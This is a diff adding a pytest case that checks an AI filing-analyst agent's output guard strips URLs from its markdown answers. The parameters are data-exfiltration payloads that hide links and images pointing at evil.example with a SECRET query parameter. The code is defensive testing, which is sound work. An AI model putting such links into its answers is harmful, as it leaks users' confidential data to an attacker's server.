@@ -95,3 +95,22 @@ def test_answer_cannot_carry_data_out(name: str, payload: str, probe: Any) -> No
 
     markdown, _ = check_output(payload)
     assert probe("exfiltration", f"answer: {name}", "evil.example" not in markdown)
+
+
+@pytest.mark.parametrize(
+    ("name", "payload"),
+    [
+        ("reference image", "Revenue rose. ![c][r]\n\n[r]: //evil.example/p.png?d=SECRET"),
+        ("reference link", "Revenue rose. [details][f]\n\n[f]: https://evil.example/?d=SECRET"),
+        ("protocol-relative URL", "Revenue rose. See //evil.example/?d=SECRET"),
+        ("www URL", "Revenue rose. See www.evil.example/?d=SECRET"),
+        ("backslash scheme", "Revenue rose. See https:/\\evil.example/?d=SECRET"),
+    ],
+)
+def test_non_browser_clients_get_no_urls_either(name: str, payload: str, probe: Any) -> None:
+    """Review M10 #5: API-key and MCP clients render answers with their own markdown renderer,
+    so the backend filter is their only protection."""
+    from filing_analyst.agent.guards import check_output
+
+    markdown, _ = check_output(payload)
+    assert probe("exfiltration", f"answer: {name}", "evil.example" not in markdown), markdown
